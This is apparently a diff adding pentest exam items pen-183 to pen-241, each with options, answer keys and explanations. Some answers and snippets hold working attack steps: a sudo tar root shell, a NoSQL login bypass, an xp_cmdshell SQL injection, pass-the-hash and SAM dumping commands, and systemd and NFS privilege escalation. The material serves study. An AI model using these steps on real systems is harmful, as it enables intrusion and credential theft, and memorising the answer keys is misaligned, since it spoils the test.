+      type: "mc",
+      prompt: "When presenting pentest findings to technical engineering leads during the readout meeting, which detail helps them prioritize remediation most efficiently?",
+      options: [
+        "Demonstrating the end-to-end attack chain showing how chained low/medium findings led to critical domain compromise",
+        "Reading raw Nmap XML output line by line for two hours",
+        "Withholding remediation guidance until a second contract is signed",
+        "Blaming individual developers by name in the slide deck"
+      ],
+      answerIndex: 0,
+      explanation: "Attack-path storytelling shows engineers exactly which choke-point controls break the entire kill chain."
+    },
+                                                                    {
+      id: "pen-184",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the default TCP port number used by DNS zone transfers (AXFR) and large DNS responses:",
+      answers: ["53"],
+      explanation: "Port 53 handles DNS; standard queries use UDP 53 while zone transfers (AXFR) run over TCP 53."
+    },
+    {
+      id: "pen-185",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the Nmap flag used to load a specific NSE script or category (--script=vuln):",
+      answers: ["--script"],
+      explanation: "The --script flag runs targeted Nmap Scripting Engine scripts like smb-vuln-ms17-010 or http-enum."
+    },
+    {
+      id: "pen-186",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Review the dirsearch command below. What does -e php,bak,txt instruct the scanner to append?",
+      snippet: "dirsearch -u https://example.com -e php,bak,txt",
+      options: [
+        "Testing candidate filenames with .php, .bak, and .txt extensions to find hidden scripts and backups",
+        "Encrypting all outbound HTTP traffic with AES-256",
+        "Enumerating Active Directory Domain Admins via LDAP",
+        "Scanning UDP ports 1 through 1024"
+      ],
+      answerIndex: 0,
+      explanation: "Appending backup extensions like .bak and .txt uncovers exposed source code backups and config files."
+    },
+    {
+      id: "pen-187",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Which passive OSINT technique inspects public Certificate Transparency logs (crt.sh) to find internal or staging hostnames?",
+      options: [
+        "Certificate Transparency Log Enumeration",
+        "ARP Cache Poisoning",
+        "SYN Flood Port Scanning",
+        "SMB Null Session Brute-Force"
+      ],
+      answerIndex: 0,
+      explanation: "Publicly trusted TLS certificates are logged in CT logs, revealing dev, staging, and VPN subdomains."
+    },
+    {
+      id: "pen-188",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which Active Directory attack sets msDS-AllowedToActOnBehalfOfOtherIdentity on a computer object to a controlled machine account?",
+      options: [
+        "Resource-Based Constrained Delegation (RBCD) Abuse",
+        "DNS Zone Transfer",
+        "DHCP Starvation",
+        "Bluejacking"
+      ],
+      answerIndex: 0,
+      explanation: "Modifying msDS-AllowedToActOnBehalfOfOtherIdentity lets an attacker-controlled machine impersonate admins to that computer."
+    },
+    {
+      id: "pen-189",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which layer-2 attack sends forged STP BPDUs with a lower bridge priority to become the Root Bridge and intercept traffic?",
+      options: [
+        "STP Root Bridge Takeover (Yersinia)",
+        "BGP Route Flap",
+        "Kerberoasting",
+        "DNS Sinkholing"
+      ],
+      answerIndex: 0,
+      explanation: "Claiming the STP Root Bridge role forces switches to recalculate spanning trees and route trunk traffic through the attacker."
+    },
+    {
+      id: "pen-190",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Which flaw occurs when a CORS policy blindly reflects arbitrary Origin headers with Access-Control-Allow-Credentials: true?",
+      options: [
+        "Misconfigured CORS Allowing Cross-Origin Authenticated Data Theft",
+        "Directory Traversal",
+        "Clickjacking",
+        "SQL Time-Based Blind Injection"
+      ],
+      answerIndex: 0,
+      explanation: "Reflecting arbitrary origins with credentials enabled lets malicious sites read sensitive API responses from logged-in users."
+    },
+    {
+      id: "pen-191",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Review the NoSQL injection payload below sent to a MongoDB login endpoint. What is the tester doing?",
+      snippet: "POST /api/login | username: admin, password: {$ne: null}",
+      options: [
+        "Bypassing authentication by matching any password document not equal ($ne) to null",
+        "Performing a DNS zone transfer over TCP 53",
+        "Poisoning local ARP caches on the web server subnet",
+        "Cracking bcrypt hashes using rainbow tables"
+      ],
+      answerIndex: 0,
+      explanation: "MongoDB query operators like $ne injected via JSON bodies bypass password equality checks when unsanitized."
+    },
+    {
+      id: "pen-192",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "On Linux, sudo -l shows (ALL) NOPASSWD: /usr/bin/tar. How does the tester spawn a root shell?",
+      options: [
+        "Run sudo tar -cf /dev/null /dev/null --checkpoint=1 --checkpoint-action=exec=/bin/bash",
+        "Run chmod 644 /etc/passwd",
+        "Flush DNS cache with resolvectl flush-caches",
+        "Inspect listening ports with ss -tuln"
+      ],
+      answerIndex: 0,
+      explanation: "GNU tar supports --checkpoint-action=exec= commands, granting root shell execution when run via sudo."
+    },
+    {
+      id: "pen-193",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "Which Windows technique injects shellcode or a reflective DLL into the memory of a running process (explorer.exe) without touching disk?",
+      options: [
+        "Process Injection / Reflective DLL Injection",
+        "Unquoted Service Path Hijacking",
+        "ARP Cache Poisoning",
+        "DHCP Starvation"
+      ],
+      answerIndex: 0,
+      explanation: "In-memory process injection evades disk-based AV scans and blends C2 traffic inside trusted Windows processes."
+    },
+    {
+      id: "pen-194",
+      domain: "Tools & Command Recognition",
+      type: "mc",
+      prompt: "Review the netexec command below. What does --sam instruct NetExec to perform once local admin access is verified?",
+      snippet: "nxc smb 10.10.20.15 -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c --sam",
+      options: [
+        "Dump local SAM database NTLM password hashes remotely over SMB",
+        "Scan wireless 2.4 GHz channels for hidden SSIDs",
+        "Generate an SSL/TLS certificate signing request",
+        "Perform a passive Google Dork search"
+      ],
+      answerIndex: 0,
+      explanation: "NetExec's --sam flag extracts local account NTLM hashes from the target SAM registry hive."
+    },
+    {
+      id: "pen-195",
+      domain: "Wireless & Mobile Attacks",
+      type: "mc",
+      prompt: "A tester decompiles an Android APK with jadx/apktool and finds hardcoded AWS keys inside strings.xml. What methodology is this?",
+      options: [
+        "Static Application Security Testing (SAST) / Reverse Engineering",
+        "Dynamic Runtime Hooking with Frida",
+        "Bluetooth Bluejacking",
+        "Wireless Deauthentication Flood"
+      ],
+      answerIndex: 0,
+      explanation: "Decompiling APKs with jadx/apktool to inspect code and resources without running the app is static analysis."
+    },
+    {
+      id: "pen-196",
+      domain: "Cloud & Container Security",
+      type: "mc",
+      prompt: "A tester finds an exposed Kubernetes Kubelet API on TCP port 10250 allowing anonymous requests. What is the risk?",
+      options: [
+        "Attackers can query running pods and execute arbitrary commands inside containers via the Kubelet /run endpoint",
+        "Read-only access to public marketing DNS records only",
+        "Automatic rotation of all AWS KMS encryption keys",
+        "Blocking of all outbound ICMP echo requests"
+      ],
+      answerIndex: 0,
+      explanation: "An unauthenticated Kubelet API (port 10250) lets attackers list pods and invoke remote command execution."
+    },
+    {
+      id: "pen-197",
+      domain: "Engagement Management",
+      type: "mc",
+      prompt: "Which pre-engagement document formally authorizes simulated attacks against client systems, protecting testers from unauthorized access liability?",
+      options: [
+        "Statement of Work (SOW) / MSA with Signed Authorization Letter",
+        "Certificate Revocation List (CRL)",
+        "Border Gateway Protocol (BGP) Peering Agreement",
+        "DHCP Lease Policy"
+      ],
+      answerIndex: 0,
+      explanation: "Explicit written authorization signed by an executive owner is mandatory before sending active probes."
+    },
+    {
+      id: "pen-198",
+      domain: "Reporting & Cleanup",
+      type: "mc",
+      prompt: "Why should sensitive artifacts collected during a pentest (cracked passwords, NTDS dumps, PII screenshots) be encrypted and wiped after retention?",
+      options: [
+        "To prevent a secondary data breach if the testing firm's laptops or storage servers are compromised",
+        "To avoid writing remediation guidance in the report",
+        "Because encrypted files run faster in Hashcat",
+        "To prevent the client from verifying findings"
+      ],
+      answerIndex: 0,
+      explanation: "Encrypting and purging client proof-of-concept dumps minimizes liability and prevents data leaks."
+    },
+                                                                 {
+      id: "pen-199",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the default TCP port number used by FTP (File Transfer Protocol) control connections, often checked for anonymous login:",
+      answers: ["21"],
+      explanation: "TCP port 21 handles FTP control commands and frequently allows anonymous login on misconfigured servers."
+    },
+    {
+      id: "pen-200",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the Nmap flag used to scan all 65,535 TCP ports (-p-):",
+      answers: ["-p-"],
+      explanation: "-p- is shorthand for -p 1-65535, ensuring high-numbered non-standard ports are not missed."
+    },
+    {
+      id: "pen-201",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Review the crackmapexec / netexec command below. What does --rid-brute enumerate without needing admin privileges?",
+      snippet: "nxc smb 10.10.20.10 -u guest -p '' --rid-brute",
+      options: [
+        "Domain usernames and groups by cycling through Relative Identifiers (RIDs) over SMB/RPC",
+        "Wireless WPA2 pre-shared keys on 5 GHz channels",
+        "AWS IAM role trust policies",
+        "Linux kernel module vulnerabilities"
+      ],
+      answerIndex: 0,
+      explanation: "RID cycling queries sequential Security Identifiers (SIDs) via MSRPC to list valid Active Directory users and groups."
+    },
+    {
+      id: "pen-202",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Which reconnaissance tool crawls a target web application to extract endpoints, JavaScript files, forms, and hidden API routes?",
+      snippet: "katana -u https://example.com -jc",
+      options: [
+        "Katana / GoSpider",
+        "Responder",
+        "Aircrack-ng",
+        "Hashcat"
+      ],
+      answerIndex: 0,
+      explanation: "Katana parses HTML and JavaScript files (-jc) to map modern single-page app routes and API endpoints."
+    },
+    {
+      id: "pen-203",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which Active Directory misconfiguration allows a low-privileged domain user to add up to 10 fake computer objects to the domain by default?",
+      options: [
+        "ms-DS-MachineAccountQuota (MAQ) Defaulting to 10",
+        "SMB Signing Required on All Hosts",
+        "DNSSEC Zone Signing",
+        "802.1X Port Authentication"
+      ],
+      answerIndex: 0,
+      explanation: "A non-zero MachineAccountQuota lets attackers create rogue machine accounts (with addcomputer.py) for RBCD or relay attacks."
+    },
+    {
+      id: "pen-204",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which attack targets IPv6-enabled Windows networks where an attacker runs mitm6 to answer DHCPv6 requests, become the default IPv6 DNS server, and relay WPAD/SMB authentication?",
+      options: [
+        "mitm6 DHCPv6 DNS Takeover + NTLM Relay",
+        "ARP Cache Poisoning",
+        "BGP Route Flap",
+        "Bluejacking"
+      ],
+      answerIndex: 0,
+      explanation: "Windows prioritizes IPv6 over IPv4 by default, allowing mitm6 to spoof IPv6 DNS replies and capture/relay NTLM auth."
+    },
+    {
+      id: "pen-205",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Which web vulnerability occurs when an attacker registers an expired external cloud resource (such as an unclaimed GitHub Pages, Heroku, or S3 endpoint) still pointed to by a target's DNS CNAME record?",
+      options: [
+        "Subdomain Takeover",
+        "SQL Boolean Blind Injection",
+        "Clickjacking",
+        "Directory Traversal"
+      ],
+      answerIndex: 0,
+      explanation: "Dangling DNS CNAME records pointing to deleted third-party services let attackers claim the hostname and serve malicious content."
+    },
+    {
+      id: "pen-206",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Which vulnerability occurs when two concurrent HTTP requests exploit a time-of-check to time-of-use (TOCTOU) gap—such as redeeming a single-use gift card code multiple times simultaneously?",
+      options: [
+        "Race Condition (Limit Overrun)",
+        "Stored Cross-Site Scripting",
+        "XML External Entity Injection",
+        "Open Redirect"
+      ],
+      answerIndex: 0,
+      explanation: "Sending parallel requests via Burp Repeater single-packet attacks exploits missing database locks during balance checks."
+    },
+    {
+      id: "pen-207",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "On Linux, a tester checks /etc/exports and sees /srv/share *(rw,sync,no_root_squash). How does the tester escalate to root from their Kali machine?",
+      options: [
+        "Mount the NFS share on Kali as root, copy /bin/bash onto the share with chmod +s (SUID), and run it on the target",
+        "Run arp -d to clear the ARP table",
+        "Disable SSH on port 22",
+        "Change the local DNS server to 8.8.8.8"
+      ],
+      answerIndex: 0,
+      explanation: "no_root_squash preserves root UID 0 across NFS mounts, letting an attacker drop a root-owned SUID binary onto the target."
+    },
+    {
+      id: "pen-208",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "Which Windows credential access technique extracts plaintext passwords or NTLM hashes stored inside unattended Windows installation files (C:\\Windows\\Panther\\Unattend.xml)?",
+      options: [
+        "Unattend.xml Cleartext/Base64 Credential Discovery",
+        "Kerberoasting",
+        "DNS Zone Transfer",
+        "VLAN Double Tagging"
+      ],
+      answerIndex: 0,
+      explanation: "Automated Windows deployments often leave Administrator passwords inside Unattend.xml or sysprep.xml files."
+    },
+    {
+      id: "pen-209",
+      domain: "Tools & Command Recognition",
+      type: "mc",
+      prompt: "Review the ligolo-ng commands below. Why do many pentesters prefer Ligolo-ng over traditional SOCKS5 proxies during internal pivoting?",
+      snippet: "Kali: proxy -selfcert | Pivot: agent -connect 10.10.14.5:11601 -ignore-cert",
+      options: [
+        "It creates a native TUN network interface on Kali so Nmap SYN scans, ping, and Impacket work directly without proxychains",
+        "It cracks WPA2 handshakes 10x faster than Hashcat",
+        "It replaces Burp Suite for SQL injection testing",
+        "It performs automated phishing email delivery"
+      ],
+      answerIndex: 0,
+      explanation: "Ligolo-ng routes packets at the network layer via a TUN adapter, eliminating SOCKS proxy limitations."
+    },
+    {
+      id: "pen-210",
+      domain: "Wireless & Mobile Attacks",
+      type: "mc",
+      prompt: "Which wireless encryption protocol introduced Simultaneous Authentication of Equals (SAE / Dragonfly handshake) and mandatory Protected Management Frames (802.11w) to defeat offline dictionary cracking and deauth floods?",
+      options: [
+        "WPA3-Personal",
+        "WEP",
+        "WPA-TKIP",
+        "Open Captive Portal"
+      ],
+      answerIndex: 0,
+      explanation: "WPA3 replaces WPA2's PSK 4-way handshake with SAE and requires 802.11w management frame protection."
+    },
+    {
+      id: "pen-211",
+      domain: "Cloud & Container Security",
+      type: "mc",
+      prompt: "During an AWS assessment, a tester finds an EC2 instance running IMDSv1 instead of IMDSv2. What security control does IMDSv2 add to block simple SSRF token theft?",
+      options: [
+        "Requires a session-oriented HTTP PUT request with an X-aws-ec2-metadata-token-ttl-seconds header before reading metadata",
+        "Disables all outbound internet access from the VPC",
+        "Forces all S3 buckets to be public",
+        "Encrypts IAM keys with WEP"
+      ],
+      answerIndex: 0,
+      explanation: "IMDSv2 requires a custom PUT header and session token, blocking standard GET-based SSRF vulnerabilities."
+    },
+    {
+      id: "pen-212",
+      domain: "Engagement Management",
+      type: "mc",
+      prompt: "Which threat intelligence framework maps adversary tactics, techniques, and sub-techniques (such as T1003 OS Credential Dumping) to structure red team emulations and pentest reports?",
+      options: [
+        "MITRE ATT&CK",
+        "OWASP ZAP",
+        "PCI DSS",
+        "SMTP"
+      ],
+      answerIndex: 0,
+      explanation: "MITRE ATT&CK provides a standardized taxonomy of adversary behaviors used to plan and map assessment findings."
+    },
+    {
+      id: "pen-213",
+      domain: "Reporting & Cleanup",
+      type: "mc",
+      prompt: "When a critical vulnerability (such as unauthenticated RCE on a public payment server) is discovered mid-engagement, when should the tester notify the client?",
+      options: [
+        "Immediately via an out-of-band critical finding alert rather than waiting until the end of the multi-week test",
+        "Only after all 300 pages of the final report are printed",
+        "Never, unless the client asks specifically about that server",
+        "By posting a screenshot in a public Discord server"
+      ],
+      answerIndex: 0,
+      explanation: "Critical exposures require immediate escalation so the client can remediate active internet-facing threats right away."
+    },
+                                                                  {
+      id: "pen-214",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the default TCP port number used by SMTP (Simple Mail Transfer Protocol) for mail relay and user enumeration:",
+      answers: ["25"],
+      explanation: "TCP port 25 is the standard SMTP mail transfer port probed with VRFY, EXPN, and RCPT TO commands."
+    },
+    {
+      id: "pen-215",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the Nmap flag used to perform an aggressive scan combining OS detection, version detection, script scanning, and traceroute (-A):",
+      answers: ["-A"],
+      explanation: "-A enables OS detection (-O), version scanning (-sV), default NSE scripts (-sC), and traceroute in one flag."
+    },
+    {
+      id: "pen-216",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Review the masscan command below. Why do pentesters use Masscan before running Nmap across massive /16 subnets?",
+      snippet: "masscan 10.0.0.0/16 -p80,443,445,3389 --rate=10000",
+      options: [
+        "Masscan uses an asynchronous custom TCP/IP stack to sweep millions of IPs rapidly before targeted Nmap service scans",
+        "Masscan cracks NTLMv2 hashes using GPU rules",
+        "Masscan poisons LLMNR broadcasts on local VLANs",
+        "Masscan performs authenticated SQL database dumps"
+      ],
+      answerIndex: 0,
+      explanation: "Masscan transmits asynchronous raw packets at high speed to discover live ports quickly across large IP ranges."
+    },
+    {
+      id: "pen-217",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Which OSINT tool queries historical webpage snapshots archived over time, helping testers uncover old API endpoints, retired login pages, and leaked secrets?",
+      options: [
+        "Wayback Machine / waybackurls / gau",
+        "Responder",
+        "Aircrack-ng",
+        "BloodHound"
+      ],
+      answerIndex: 0,
+      explanation: "waybackurls and gau pull archived URLs from the Wayback Machine and Common Crawl to reveal forgotten parameters and endpoints."
+    },
+    {
+      id: "pen-218",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which Active Directory attack abuses weak ACL permissions (WriteOwner, WriteDACL, GenericAll, or ForceChangePassword) discovered in BloodHound to take control of a high-value group or user?",
+      options: [
+        "Active Directory ACL / Object Takeover Abuse",
+        "DNS Zone Transfer",
+        "DHCP Starvation",
+        "Bluetooth Bluejacking"
+      ],
+      answerIndex: 0,
+      explanation: "Outbound ACL edges in BloodHound let attackers reset passwords, add themselves to groups, or grant DCSync rights."
+    },
+    {
+      id: "pen-219",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which network attack exploits Cisco Discovery Protocol (CDP) or Link Layer Discovery Protocol (LLDP) broadcasts to leak switch models, IOS versions, management IPs, and native VLAN IDs passively?",
+      options: [
+        "Passive Layer-2 Discovery Protocol Sniffing (Wireshark / Yersinia)",
+        "Kerberoasting",
+        "SQL Time-Based Blind Injection",
+        "WPS PIN Brute-Force"
+      ],
+      answerIndex: 0,
+      explanation: "Network switches broadcast CDP/LLDP frames every 30-60 seconds, revealing exact hardware models and VLAN topology."
+    },
+    {
+      id: "pen-220",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Which web vulnerability occurs when an application uses predictable session identifiers or fails to invalidate a user's old session cookie after login, allowing an attacker who set the cookie beforehand to hijack the authenticated session?",
+      options: [
+        "Session Fixation",
+        "Clickjacking",
+        "Directory Traversal",
+        "Subdomain Takeover"
+      ],
+      answerIndex: 0,
+      explanation: "Session fixation occurs when a web server accepts an attacker-supplied session ID and upgrades that same ID upon victim login."
+    },
+    {
+      id: "pen-221",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Review the HTTP response header below. Which cookie security attribute prevents client-side JavaScript (such as an XSS payload) from reading document.cookie?",
+      snippet: "Set-Cookie: sessionid=xyz123; Secure; HttpOnly; SameSite=Strict",
+      options: [
+        "HttpOnly",
+        "SameSite=None",
+        "Max-Age",
+        "Domain"
+      ],
+      answerIndex: 0,
+      explanation: "The HttpOnly flag blocks JavaScript access to cookies via document.cookie, mitigating session theft via XSS."
+    },
+    {
+      id: "pen-222",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "On a compromised Linux host, a tester finds a world-writable systemd service unit file (/etc/systemd/system/custom.service) running as root. How does the tester escalate?",
+      options: [
+        "Edit ExecStart= in custom.service to execute a reverse shell or SUID bash copy and trigger a service/system restart",
+        "Run ip addr flush dev eth0",
+        "Delete /etc/resolv.conf",
+        "Run netstat -rn to inspect routes"
+      ],
+      answerIndex: 0,
+      explanation: "Modifying ExecStart inside a writable root systemd unit file executes attacker commands as root when the service starts."
+    },
+    {
+      id: "pen-223",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "Which Windows post-exploitation tool (written in C#) executes Kerberoasting, AS-REP Roasting, Pass-the-Ticket, and TGT delegation abuse directly in memory on a compromised Windows host?",
+      options: [
+        "Rubeus",
+        "Gobuster",
+        "Nikto",
+        "Kismet"
+      ],
+      answerIndex: 0,
+      explanation: "Rubeus is a C# offensive Kerberos toolset used for ticket extraction, forging, renewal, and roasting attacks."
+    },
+    {
+      id: "pen-224",
+      domain: "Tools & Command Recognition",
+      type: "mc",
+      prompt: "Review the Evil-WinRM command below. What does the -H flag allow the pentester to do against the Windows target?",
+      snippet: "evil-winrm -i 10.10.20.15 -u Administrator -H 8846f7eaee8fb117ad06bdd830b7586c",
+      options: [
+        "Authenticate via Pass-the-Hash over WinRM (port 5985) using the NT hash to get an interactive PowerShell session",
+        "Brute-force wireless WPA2 handshakes",
+        "Perform an unauthenticated DNS zone transfer",
+        "Scan all 65,535 UDP ports"
+      ],
+      answerIndex: 0,
+      explanation: "evil-winrm supports -H for Pass-the-Hash authentication directly into a remote Windows PowerShell shell."
+    },
+    {
+      id: "pen-225",
+      domain: "Wireless & Mobile Attacks",
+      type: "mc",
+      prompt: "Which wireless tool captures 802.11 management and data frames in monitor mode and displays nearby BSSIDs, channels, encryption types, and connected station MAC addresses?",
+      snippet: "airodump-ng wlan0mon",
+      options: [
+        "airodump-ng",
+        "sqlmap",
+        "bloodhound-python",
+        "impacket-secretsdump"
+      ],
+      answerIndex: 0,
+      explanation: "airodump-ng sniffs raw 802.11 frames to map access points, channels, clients, and capture WPA2 handshakes."
+    },
+    {
+      id: "pen-226",
+      domain: "Cloud & Container Security",
+      type: "mc",
+      prompt: "Which open-source cloud auditing tool enumerates AWS, Azure, or GCP configurations against security benchmarks to identify exposed storage buckets, overly permissive IAM policies, and unencrypted volumes?",
+      options: [
+        "ScoutSuite / Prowler / Pacu",
+        "Aircrack-ng",
+        "Responder",
+        "Ettercap"
+      ],
+      answerIndex: 0,
+      explanation: "ScoutSuite and Prowler audit multi-cloud postures, while Pacu serves as an AWS offensive exploitation framework."
+    },
+    {
+      id: "pen-227",
+      domain: "Engagement Management",
+      type: "mc",
+      prompt: "Which vulnerability management metric measures the percentage of systems remediated over time or tracks the average age of critical findings from discovery to closure?",
+      options: [
+        "Mean Time to Remediate (MTTR)",
+        "Maximum Transmission Unit (MTU)",
+        "Time to Live (TTL)",
+        "Round-Trip Time (RTT)"
+      ],
+      answerIndex: 0,
+      explanation: "Mean Time to Remediate (MTTR) tracks how quickly security and engineering teams close verified vulnerabilities."
+    },
+    {
+      id: "pen-228",
+      domain: "Reporting & Cleanup",
+      type: "mc",
+      prompt: "Why should a penetration test report clearly state scope limitations, testing dates, and any constraints (such as rate-limiting or untested third-party SaaS endpoints)?",
+      options: [
+        "So stakeholders understand that a clean report does not guarantee zero vulnerabilities outside the tested scope and timeframe",
+        "To blame the client if a server crashes",
+        "To avoid providing CVSS severity scores",
+        "To hide skipped testing objectives"
+      ],
+      answerIndex: 0,
+      explanation: "Documenting scope and point-in-time constraints sets accurate expectations for leadership, auditors, and regulators."
+    },
+                                                                   {
+      id: "pen-229",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the default TCP port number used by NFS (Network File System) on Linux servers, often enumerated with showmount -e:",
+      answers: ["2049"],
+      explanation: "TCP/UDP port 2049 is the default NFS port; misconfigured exports can expose sensitive files or root_squash flaws."
+    },
+    {
+      id: "pen-230",
+      domain: "Reconnaissance & Enumeration",
+      type: "recall",
+      prompt: "Type the Nmap flag used to perform a TCP ACK scan (-sA) to map firewall stateful vs. stateless rule sets:",
+      answers: ["-sA"],
+      explanation: "-sA sends TCP ACK packets to determine whether firewall ports are filtered or unfiltered without opening sessions."
+    },
+    {
+      id: "pen-231",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Review the httpx command below. Why do pentesters pipe discovered subdomains into httpx during external reconnaissance?",
+      snippet: "subfinder -d target.com -silent | httpx -title -status-code -tech-detect",
+      options: [
+        "To probe which subdomains are actively serving HTTP/HTTPS and fingerprint status codes, page titles, and web tech",
+        "To crack WPA2 wireless handshakes using GPU acceleration",
+        "To poison local ARP caches on a switched network",
+        "To dump Active Directory NTDS.dit hashes"
+      ],
+      answerIndex: 0,
+      explanation: "httpx filters live web servers from raw DNS subdomain lists while capturing titles, status codes, and technologies."
+    },
+    {
+      id: "pen-232",
+      domain: "Reconnaissance & Enumeration",
+      type: "mc",
+      prompt: "Which metadata extraction tool inspects downloaded PDF, DOCX, and image files from a target's public website to uncover internal usernames, software versions, and file paths?",
+      snippet: "exiftool annual_report.pdf",
+      options: [
+        "ExifTool / FOCA",
+        "Responder",
+        "Aircrack-ng",
+        "Hydra"
+      ],
+      answerIndex: 0,
+      explanation: "ExifTool and FOCA extract author names, internal directory paths, and OS versions embedded inside public documents."
+    },
+    {
+      id: "pen-233",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which Active Directory misconfiguration occurs when SMB Signing is not enforced on member servers, allowing an attacker to relay captured NTLM authentications to execute code remotely?",
+      options: [
+        "SMB Signing Disabled / Not Required",
+        "DNSSEC Validation Enabled",
+        "802.1X EAP-TLS Authentication",
+        "LDAP Channel Binding Enforced"
+      ],
+      answerIndex: 0,
+      explanation: "Without SMB signing required, attackers can relay NTLM authentication frames to other hosts using ntlmrelayx."
+    },
+    {
+      id: "pen-234",
+      domain: "Network & Active Directory Attacks",
+      type: "mc",
+      prompt: "Which Windows file holds the entire Active Directory database—including every domain user, computer, and password hash—stored at C:\\Windows\\NTDS\\NTDS.dit on Domain Controllers?",
+      options: [
+        "NTDS.dit",
+        "etc/shadow",
+        "boot.ini",
+        "hosts.allow"
+      ],
+      answerIndex: 0,
+      explanation: "NTDS.dit is the core Active Directory database file extracted via ntdsutil, Volume Shadow Copy, or DCSync."
+    },
+    {
+      id: "pen-235",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Which web vulnerability occurs when an application includes a SameSite=None cookie without the Secure flag or omits CSRF tokens, enabling cross-site state-changing requests?",
+      options: [
+        "Cross-Site Request Forgery (CSRF)",
+        "SQL UNION Injection",
+        "Directory Traversal",
+        "Subdomain Takeover"
+      ],
+      answerIndex: 0,
+      explanation: "Missing anti-CSRF tokens and weak SameSite cookie policies allow malicious external sites to trigger authenticated actions."
+    },
+    {
+      id: "pen-236",
+      domain: "Web Application Exploitation",
+      type: "mc",
+      prompt: "Review the SQL injection payload below. Which database-specific built-in procedure on Microsoft SQL Server allows an attacker with sa privileges to execute Windows OS commands directly?",
+      snippet: "'; EXEC xp_cmdshell('whoami');--",
+      options: [
+        "xp_cmdshell",
+        "LOAD_FILE",
+        "pg_sleep",
+        "DBMS_LOCK"
+      ],
+      answerIndex: 0,
+      explanation: "xp_cmdshell is a stored procedure in MSSQL that spawns a Windows command shell and returns output as rows."
+    },
+    {
+      id: "pen-237",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "On a compromised Linux host, a tester finds a writable Python library file (/usr/lib/python3.11/random.py) imported by a root-scheduled Python script. What escalation vector is this?",
+      options: [
+        "Python Library Hijacking",
+        "Kernel Dirty COW Exploit",
+        "ARP Cache Poisoning",
+        "DNS Zone Transfer"
+      ],
+      answerIndex: 0,
+      explanation: "Modifying a writable Python module imported by a root script executes attacker code as root when the script runs."
+    },
+    {
+      id: "pen-238",
+      domain: "Post-Exploitation & Privilege Escalation",
+      type: "mc",
+      prompt: "Which Windows privilege allows a user to read any file on the NTFS filesystem regardless of ACL permissions—commonly abused to copy locked SAM, SYSTEM, and NTDS.dit hives?",
+      options: [
+        "SeBackupPrivilege",
+        "SeShutdownPrivilege",
+        "SeChangeNotifyPrivilege",
+        "SeTimeZonePrivilege"
+      ],
+      answerIndex: 0,
+      explanation: "SeBackupPrivilege bypasses NTFS file read ACLs for backup operations, letting attackers dump registry hives and NTDS.dit."
+    },
+    {
+      id: "pen-239",
+      domain: "Tools & Command Recognition",
+      type: "mc",
+      prompt: "Review the hashcat command below. What does -m 13100 instruct Hashcat to crack?",
+      snippet: "hashcat -m 13100 kerberoast_hashes.txt rockyou.txt",
+      options: [
+        "Kerberos 5 TGS-REP etype 23 (Kerberoast) service account hashes",
+        "Raw Linux MD5 crypt hashes",
+        "WPA2 PMKID wireless handshakes",
+        "JSON Web Token HS256 secrets"
+      ],
+      answerIndex: 0,
+      explanation: "Hashcat mode 13100 cracks RC4-HMAC Kerberos TGS-REP tickets extracted during Kerberoasting."
+    },
+    {
+      id: "pen-240",
+      domain: "Wireless & Mobile Attacks",
+      type: "mc",
+      prompt: "Which Bluetooth attack exploits unauthorized OBEX/AT command access to secretly read contacts, text messages, call logs, or emails from a victim's mobile device?",
+      options: [
+        "Bluesnarfing",
+        "Bluejacking",
+        "KRACK",
+        "Evil Twin"
+      ],
+      answerIndex: 0,
+      explanation: "Bluesnarfing steals private information from a Bluetooth device (whereas Bluejacking only sends unsolicited messages)."
+    },
+    {
+      id: "pen-241",
+      domain: "Cloud & Container Security",
+      type: "mc",
+      prompt: "During an AWS engagement, a tester finds an IAM user with iam:CreateAccessKey permissions on Resource: *. How can the tester escalate privileges?",
+      options: [
+        "Generate a new programmatic Access Key ID and Secret Access Key for an existing Administrator user",
+        "Run an Nmap UDP scan against localhost",
+        "Modify /etc/resolv.conf on Kali",
+        "Perform an ARP spoof against AWS S3"
+      ],
+      answerIndex: 0,
